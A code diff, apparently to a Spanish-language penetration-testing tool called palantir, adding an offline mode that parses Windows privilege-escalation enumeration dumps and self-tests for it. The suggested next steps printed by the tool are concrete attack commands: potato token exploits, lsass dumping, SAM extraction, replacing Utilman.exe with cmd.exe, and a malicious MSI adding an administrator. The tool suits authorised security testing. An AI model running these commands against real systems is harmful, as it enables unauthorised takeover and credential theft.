@@ -161,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.16.0"
+__version__ = "2.17.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -12099,6 +12099,228 @@ def _parse_install_elevated(out):
         if "AlwaysInstallElevated Status: 0" in payload:
             return 0
     return None
+
+
+# ───────────────────────── Privesc Windows offline (--winpeas) ─────────────────────────
+# Distila un volcado de enumeración de privesc Windows (winPEAS, o pegas DIRECTOS de 'whoami
+# /priv', 'reg query …\Installer', 'sc qc'/'wmic service') en los vectores explotables con el
+# comando concreto. Se apoya SOLO en formatos ESTABLES (la tabla de 'whoami /priv', el valor de
+# registro AlwaysInstallElevated, la ruta de imagen del servicio) y NUNCA en el coloreado/prosa
+# de winPEAS, que cambia entre versiones — justo lo contrario del ruido que palantir intenta
+# evitar. palantir SOLO DETECTA y apunta la técnica: no ejecuta ni sube nada (no tiene shell en
+# el objetivo), igual que el resto de next-steps. Cada privilegio peligroso → (sev, por qué,
+# comando(s) de explotación). Rutas Windows, SeImpersonate→potato, SeBackup→SAM, etc.
+_WINPEAS_PRIV_EXPLOIT = {
+    "SeImpersonatePrivilege": ("critica", "impersonar un token → SYSTEM con un 'potato'", [
+        "PrintSpoofer64.exe -i -c cmd   # SeImpersonate → SYSTEM (Server 2016-2019 / Win10)",
+        "GodPotato -cmd 'cmd /c whoami'   # alternativa moderna (donde JuicyPotato ya no vale)",
+        "JuicyPotatoNG.exe -t * -p C:\\Windows\\System32\\cmd.exe -a '/c whoami'   # si los anteriores fallan",
+    ]),
+    "SeAssignPrimaryTokenPrivilege": ("critica", "equivale a SeImpersonate → SYSTEM con un 'potato'", [
+        "PrintSpoofer64.exe -i -c cmd   # SeAssignPrimaryToken → SYSTEM",
+        "GodPotato -cmd 'cmd /c whoami'   # alternativa moderna",
+    ]),
+    "SeDebugPrivilege": ("critica", "depurar cualquier proceso → volcar/inyectar lsass", [
+        "procdump64.exe -accepteula -ma lsass.exe lsass.dmp   # vuelca lsass (súbelo y crackéalo EN LOCAL)",
+        "pypykatz lsa minidump lsass.dmp   # EN LOCAL: saca hashes/claves del volcado de arriba",
+    ]),
+    "SeBackupPrivilege": ("critica", "leer cualquier fichero → volcar SAM/SYSTEM (o NTDS.dit en un DC)", [
+        "reg save HKLM\\SAM sam.hive & reg save HKLM\\SYSTEM system.hive   # copia las ramas",
+        "impacket-secretsdump -sam sam.hive -system system.hive LOCAL   # EN LOCAL: hashes de cuentas locales",
+        "# en un DC: diskshadow/robocopy /b para copiar C:\\Windows\\NTDS\\ntds.dit → secretsdump del dominio",
+    ]),
+    "SeRestorePrivilege": ("critica", "escribir cualquier fichero/clave → secuestrar un binario de SYSTEM", [
+        "# sobrescribe el binario de un servicio que corra como SYSTEM (o usa el truco sethc.exe/Utilman.exe)",
+        "# SeRestore concede WRITE_DAC: también puedes reconfigurar un servicio y su binPath",
+    ]),
+    "SeTakeOwnershipPrivilege": ("critica", "tomar propiedad de cualquier objeto → DACL de un binario de SYSTEM", [
+        "takeown /f C:\\Windows\\System32\\Utilman.exe",
+        "icacls C:\\Windows\\System32\\Utilman.exe /grant %USERNAME%:F   # luego reemplázalo por cmd.exe y lanza Utilman desde el login",
+    ]),
+    "SeLoadDriverPrivilege": ("alta", "cargar un driver → EoP con un driver vulnerable (BYOVD, p.ej. Capcom.sys)", [
+        "# carga un driver vulnerable conocido con un loader de SeLoadDriver y explota su IOCTL → SYSTEM",
+    ]),
+    "SeManageVolumePrivilege": ("alta", "control total del volumen → escritura arbitraria → DLL hijack de SYSTEM", [
+        "SeManageVolumeExploit.exe   # ganas escritura en C:\\Windows\\System32 → planta una DLL secuestrable (p.ej. tzres.dll)",
+    ]),
+    "SeTcbPrivilege": ("critica", "actuar como parte del SO → forjar un token con cualquier SID/grupo", [
+        "# con SeTcb puedes construir un token privilegiado (añadirte el SID de SYSTEM / Administrators)",
+    ]),
+    "SeCreateTokenPrivilege": ("critica", "crear un token arbitrario → SYSTEM", [
+        "# forja un token con el SID de SYSTEM/Administrators (PoC tipo NtCreateToken / 'Create Token' de Potato)",
+    ]),
+}
+
+# Línea de la tabla de 'whoami /priv' (formato Windows FIJO, lo incluye winPEAS verbatim): el
+# nombre del privilegio y su estado (Enabled/Disabled) van SIEMPRE en la misma línea.
+_WIN_PRIV_STATE_RE = re.compile(r"(Se[A-Za-z]+Privilege)\b.*?\b(Enabled|Disabled)\b")
+
+
+def _parse_win_privs(out):
+    """{privilegio: habilitado?} de un volcado Windows. Dos formas: (1) la tabla de 'whoami /priv'
+    (nombre + Enabled/Disabled en la misma línea, autoritativa); (2) una lista suelta donde el
+    privilegio aparece solo en su línea (winPEAS lista los privilegios del token → habilitado,
+    salvo que la línea diga 'Disabled'). La tabla manda; 'Enabled' en cualquier sitio gana a
+    'Disabled'. Puro → testeable sin red."""
+    text = _ANSI_RE.sub("", out or "")
+    lines = text.splitlines()
+    state = {}
+    for line in lines:                                   # (1) tabla con estado explícito
+        m = _WIN_PRIV_STATE_RE.search(line)
+        if m:
+            en = m.group(2).lower() == "enabled"
+            state[m.group(1)] = state.get(m.group(1), False) or en
+    for line in lines:                                   # (2) nombre suelto (token-held)
+        s = line.strip().lstrip("*-•·>+\t ").strip()
+        if re.fullmatch(r"Se[A-Za-z]+Privilege", s) and s not in state and "disabled" not in line.lower():
+            state[s] = True
+    return state
+
+
+def _parse_always_install_elevated_dump(out):
+    """Conjunto de ramas ('HKLM'/'HKCU') donde AlwaysInstallElevated=1, de un volcado de 'reg
+    query …\\Installer' o de winPEAS. HKLM **y** HKCU a la vez = explotable (instalar un MSI como
+    SYSTEM); una sola no basta. Tolera 'REG_DWORD 0x1', '= 1', ': 1' y el valor en línea propia
+    tras la cabecera de la rama. Puro → testeable sin red."""
+    text = _ANSI_RE.sub("", out or "")
+    val_re = re.compile(r"AlwaysInstallElevated\b[^0-9A-Za-z]*(?:REG_DWORD)?[^0-9A-Za-z]*(0x0*[01]|[01])\b", re.I)
+    hives, cur = set(), None
+    for line in text.splitlines():
+        u = line.upper()
+        if "HKEY_LOCAL_MACHINE" in u or re.search(r"\bHKLM\b", u):
+            cur = "HKLM"
+        elif "HKEY_CURRENT_USER" in u or re.search(r"\bHKCU\b", u):
+            cur = "HKCU"
+        m = val_re.search(line)
+        if not m:
+            continue
+        tok = m.group(1).lower()
+        try:
+            enabled = (int(tok, 16) if tok.startswith("0x") else int(tok)) == 1
+        except ValueError:
+            enabled = False
+        if not enabled:
+            continue
+        if "HKEY_LOCAL_MACHINE" in u or re.search(r"\bHKLM\b", u):
+            hives.add("HKLM")
+        elif "HKEY_CURRENT_USER" in u or re.search(r"\bHKCU\b", u):
+            hives.add("HKCU")
+        elif cur:
+            hives.add(cur)
+    return hives
+
+
+def _unquoted_hijack_points(path):
+    """Puntos de intercepción de una ruta SIN comillas con espacios: Windows prueba cada prefijo +
+    '.exe' en cada espacio. 'C:\\Program Files\\Some Dir\\svc.exe' → ['C:\\Program.exe',
+    'C:\\Program Files\\Some.exe']. Puro → testeable sin red."""
+    parts = path.split("\\")
+    pts, prefix = [], parts[0]
+    for comp in parts[1:-1]:                              # solo directorios (no el .exe final)
+        words = comp.split(" ")
+        if len(words) > 1:
+            pts.append(prefix + "\\" + words[0] + ".exe")
+        prefix = prefix + "\\" + comp
+    return pts
+
+
+def _unquoted_service_hijacks(out):
+    """[(ruta, [puntos de intercepción])] de rutas de imagen de servicio SIN comillas con un
+    espacio en un directorio padre (privesc clásico de 'unquoted service path'). Ignora rutas
+    entrecomilladas (no vulnerables) y las de C:\\Windows\\ (no escribibles por un usuario
+    normal). Puro → testeable sin red."""
+    text = _ANSI_RE.sub("", out or "")
+    path_re = re.compile(r"([A-Za-z]:\\[^\n\"]*?\.exe)\b", re.I)
+    found = {}
+    for line in text.splitlines():
+        for m in path_re.finditer(line):
+            start = m.start(1)
+            if start > 0 and line[start - 1] == '"':      # ruta entrecomillada → segura
+                continue
+            path = m.group(1)
+            dir_part = path.rsplit("\\", 1)[0]
+            if " " not in dir_part:                        # sin espacio en un padre → no vulnerable
+                continue
+            if dir_part.upper().startswith("C:\\WINDOWS"):  # dir de sistema → no escribible
+                continue
+            if path not in found:
+                found[path] = _unquoted_hijack_points(path)
+    return list(found.items())
+
+
+def _winpeas_findings(out):
+    """Distila un volcado de privesc Windows (winPEAS / pegas de 'whoami /priv', 'reg query',
+    'sc qc') en un resultado _fp con hallazgos + comandos de explotación concretos. Solo señales
+    de formato ESTABLE (ver el comentario de _WINPEAS_PRIV_EXPLOIT). Puro → testeable sin red."""
+    res = _fp("winpeas", "Privesc Windows (winPEAS / enum offline)", [])
+    for priv, enabled in sorted(_parse_win_privs(out).items()):
+        if not enabled or priv not in _WINPEAS_PRIV_EXPLOIT:
+            continue
+        sev, why, cmds = _WINPEAS_PRIV_EXPLOIT[priv]
+        txt = f"privesc Windows: «{priv}» habilitado → {why}"
+        res["findings"].append((sev, txt))
+        res["next"] += cmds
+        _attach_cmd(res, txt, cmds[:3])
+    aie = _parse_always_install_elevated_dump(out)
+    if {"HKLM", "HKCU"} <= aie:
+        txt = ("privesc Windows: AlwaysInstallElevated habilitado en HKLM y HKCU → cualquier usuario "
+               "instala un MSI como SYSTEM")
+        res["findings"].append(("critica", txt))
+        cmds = [
+            "msfvenom -p windows/x64/exec CMD='net localgroup administrators USUARIO /add' -f msi -o pwn.msi   # genera el MSI EN LOCAL",
+            "msiexec /quiet /qn /i C:\\Windows\\Temp\\pwn.msi   # ejecútalo en el objetivo → corre como SYSTEM",
+        ]
+        res["next"] += cmds
+        _attach_cmd(res, txt, cmds)
+    elif aie:
+        res["findings"].append(("info", f"privesc Windows: AlwaysInstallElevated=1 solo en {' y '.join(sorted(aie))} "
+            "— hacen falta LAS DOS claves (HKLM y HKCU) para explotarlo; por sí sola no basta"))
+    for path, points in _unquoted_service_hijacks(out):
+        txt = f"privesc Windows: ruta de servicio SIN comillas con espacios — {path}"
+        res["findings"].append(("alta", txt))
+        if points:
+            parents = list(dict.fromkeys(p.rsplit("\\", 1)[0] or p for p in points))
+            c = ("icacls " + " & icacls ".join(f'"{p}"' for p in parents)
+                 + f"   # ¿alguna carpeta escribible? planta tu exe como: {' ; '.join(points)} y reinicia el servicio")
+            res["next"].append(c)
+            _attach_cmd(res, txt, [c])
+    if not res["findings"]:
+        res["findings"].append(("info", "enum de privesc Windows: sin vectores de formato estable reconocidos "
+            "(privilegios de token / AlwaysInstallElevated / rutas sin comillas) — revisa el volcado a mano "
+            "para servicios modificables, credenciales guardadas (cmdkey/Autologon/unattend) y DLL hijacking"))
+    return res
+
+
+def _run_privesc_distill(path, builder, label):
+    """Modo standalone offline (--winpeas/--linpeas): lee el volcado de 'path', lo distila con
+    'builder' (_winpeas_findings/_linpeas_findings) e imprime los vectores + comandos. No toca la
+    red ni el objetivo. Devuelve 0 (o 1 si no puede leer el fichero)."""
+    try:
+        out = Path(path).read_text(encoding="utf-8", errors="replace")
+    except OSError as e:
+        err(f"no pude leer {path}: {e}")
+        return 1
+    res = builder(out)
+    print(BANNER)
+    info(f"{label}: distilado de {path} ({len(out.splitlines())} líneas de enum)")
+    _sev_col = {"critica": C_RED, "alta": C_YELLOW, "media": C_CYAN, "info": C_GREEN}
+    for sev, txt in sorted(res["findings"], key=lambda f: SEV_ORDER.get(f[0], 9)):
+        print(f"  {_sev_col.get(sev, '')}[{sev}]{C_RESET} {txt}")
+    if res["next"]:
+        print()
+        good("Siguientes pasos (verifica antes de lanzar — palantir NO ejecuta nada):")
+        _seen = set()
+        for c in res["next"]:
+            key = c.split("   #", 1)[0].rstrip()
+            if key and key in _seen:
+                continue
+            _seen.add(key)
+            print(f"    {c}")
+    if res["missing"]:
+        warn("Herramientas no instaladas: " + ", ".join(sorted(set(res["missing"]))))
+    print()
+    info("Primer filtrado de formato estable — no sustituye revisar el volcado completo a mano.")
+    return 0
 
 
 def _parse_ntlmv1(out):
@@ -25012,6 +25234,38 @@ def selftest():
     assert _parse_printnightmare("printni... 1.1 445 H Vulnerable, next step https://github.com/ly4k/PrintNightmare") is True
     assert _parse_remove_mic("remove-... 1.1 445 H Potentially vulnerable to CVE-2019-1040, next step: ...") is True
 
+    # ── Privesc Windows offline (--winpeas): distila señales de formato ESTABLE (la tabla de
+    # 'whoami /priv', el valor de registro AlwaysInstallElevated, la ruta de imagen del servicio),
+    # NO la prosa/color de winPEAS (que varía por versión) — mismo principio anti-ruido del resto.
+    _wp_privtab = ("Privilege Name                Description            State\n"
+                   "============================= ====================== ========\n"
+                   "\x1b[1;31mSeImpersonatePrivilege\x1b[0m        Impersonate a client   Enabled\n"
+                   "SeChangeNotifyPrivilege       Bypass traverse        Enabled\n"
+                   "SeShutdownPrivilege           Shut down the system   Disabled\n")
+    _wp = _parse_win_privs(_wp_privtab)
+    assert _wp.get("SeImpersonatePrivilege") is True and _wp.get("SeShutdownPrivilege") is False   # estado de la tabla, pese al color ANSI
+    _wp_bare = _parse_win_privs("Token's privileges:\n    SeDebugPrivilege\n    SeBackupPrivilege\n")
+    assert _wp_bare.get("SeDebugPrivilege") is True and _wp_bare.get("SeBackupPrivilege") is True   # nombre suelto (token-held) → habilitado
+    _aie_both = ("HKEY_LOCAL_MACHINE\\Software\\Policies\\Microsoft\\Windows\\Installer\n"
+                 "    AlwaysInstallElevated    REG_DWORD    0x1\n"
+                 "HKEY_CURRENT_USER\\Software\\Policies\\Microsoft\\Windows\\Installer\n"
+                 "    AlwaysInstallElevated    REG_DWORD    0x1\n")
+    assert _parse_always_install_elevated_dump(_aie_both) == {"HKLM", "HKCU"}
+    assert _parse_always_install_elevated_dump("HKLM\\...\\Installer\n    AlwaysInstallElevated REG_DWORD 0x1\n") == {"HKLM"}   # una sola rama
+    assert _parse_always_install_elevated_dump("HKLM ... AlwaysInstallElevated REG_DWORD 0x0\n") == set()   # =0 → no explotable
+    assert _unquoted_hijack_points(r"C:\Program Files\Some Dir\svc.exe") == [r"C:\Program.exe", r"C:\Program Files\Some.exe"]
+    _unq = _unquoted_service_hijacks('BINARY_PATH_NAME : C:\\Program Files\\Some Dir\\svc.exe\n'
+                                     'BINARY_PATH_NAME : "C:\\Program Files\\Good\\q.exe"\n'
+                                     'BINARY_PATH_NAME : C:\\Windows\\System32\\safe.exe\n')
+    assert len(_unq) == 1 and _unq[0][0] == r"C:\Program Files\Some Dir\svc.exe"   # ignora la entrecomillada (segura) y la de C:\Windows
+    _wp_res = _winpeas_findings(_wp_privtab + _aie_both + "BINARY_PATH_NAME : C:\\Program Files\\Some Dir\\svc.exe\n")
+    _wp_next = " ".join(_wp_res["next"])
+    assert any(s == "critica" and "SeImpersonatePrivilege" in t for s, t in _wp_res["findings"]) and "PrintSpoofer" in _wp_next
+    assert any(s == "critica" and "AlwaysInstallElevated" in t for s, t in _wp_res["findings"]) and "msiexec" in _wp_next
+    assert any(s == "alta" and "SIN comillas" in t for s, t in _wp_res["findings"])
+    _wp_empty = _winpeas_findings("texto sin nada reconocible\nSeShutdownPrivilege  Shut down  Disabled\n")
+    assert len(_wp_empty["findings"]) == 1 and _wp_empty["findings"][0][0] == "info"   # sin vectores de formato estable → un único info
+
     # enum_cve
     _cve_out = ("enum_cve 1.1 445 H CVE-2021-34527 - PrintNightmare - Vulnerable\n"
                 "enum_cve 1.1 445 H CVE-2022-26925 - PetitPotam-like - Vulnerable\n")
@@ -27520,6 +27774,13 @@ def main():
                          "escanear nada. Cada argumento es una ruta a un findings.json o a la "
                          "carpeta <outdir>/<objetivo>/ de un run. Para re-tests y campañas: ver "
                          "qué apareció o se cerró desde el run anterior.")
+    g_informe.add_argument("--winpeas", metavar="FICHERO",
+                    help="Modo offline post-foothold: distila un volcado de winPEAS (o pegas "
+                         "DIRECTOS de 'whoami /priv', 'reg query …\\Installer AlwaysInstallElevated' "
+                         "o 'sc qc') en los vectores de privesc Windows con el comando de "
+                         "explotación concreto (SeImpersonate→PrintSpoofer/GodPotato, "
+                         "AlwaysInstallElevated→MSI, rutas de servicio sin comillas…) y sale. No "
+                         "escanea nada: se apoya en formatos ESTABLES, no en el coloreado de winPEAS.")
     rc_args = _load_rc_args()
     args = ap.parse_args(rc_args + sys.argv[1:])   # ~/.palantirrc primero → la CLI gana
 
@@ -27528,6 +27789,9 @@ def main():
 
     if args.diff:
         return _run_diff(args.diff[0], args.diff[1])
+
+    if args.winpeas:
+        return _run_privesc_distill(args.winpeas, _winpeas_findings, "winPEAS (privesc Windows)")
 
     if args.default_creds and args.no_creds:
         ap.error("--default-creds y --no-creds son incompatibles: --default-creds pide ejecutar "
